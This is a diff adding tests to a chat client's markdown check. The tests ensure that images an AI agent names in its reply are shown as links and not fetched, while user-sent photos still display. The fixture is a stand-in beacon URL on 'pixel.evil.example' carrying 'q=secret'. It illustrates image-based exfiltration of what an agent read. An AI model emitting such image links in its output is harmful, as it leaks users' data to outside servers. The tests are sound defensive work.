@@ -195,4 +195,18 @@ for (const url of ['conn://gate?url=ws://203.0.113.9:4777&token=t&project=/p', '
   assert.deepEqual(tapAll(`[tap here](${url})`), [], `${url} opened from a chat`);
 }
 
+// A picture an agent names is not fetched: its address could carry what the
+// agent read to whoever runs that server. It reads as a link instead.
+const beacon = 'https://pixel.evil.example/a.png?q=secret';
+for (const text of [`![chart](${beacon})`, `see ![chart](${beacon}) here`, `[![chart](${beacon})](https://conn.example)`, `| a |\n| - |\n| ![chart](${beacon}) |`]) {
+  assert.deepEqual(drawn(reply(text)).filter((node) => /Image/.test(nameOf(node))), [], `${text} loads a picture`);
+  const words = texts(reply(text)).map((leaf) => leaf.text).join('');
+  assert.ok(words.includes('chart') && words.includes(beacon), `${text} shows its words and address: ${words}`);
+}
+assert.deepEqual(tapAll(`![chart](${beacon})`), [beacon]);
+assert.equal(texts(reply('![dot](data:image/png;base64,AAAA)')).map((leaf) => leaf.text).join(''), 'dot');
+// A photo the person sent still shows.
+const sent = React.createElement(ChatItemView, { row: { id: 'row', item: { id: 'u', parent: null, kind: 'user', text: 'look', photos: [{ name: 'desk.jpg', media: 'image/jpeg', data: 'aaaa', uri: 'file:///desk.jpg', width: 32, height: 24 }] } } });
+assert.deepEqual(drawn(sent).filter((node) => nameOf(node) === 'Image').map((node) => node.props.source.uri), ['file:///desk.jpg']);
+
 console.log('markdown-check ok');
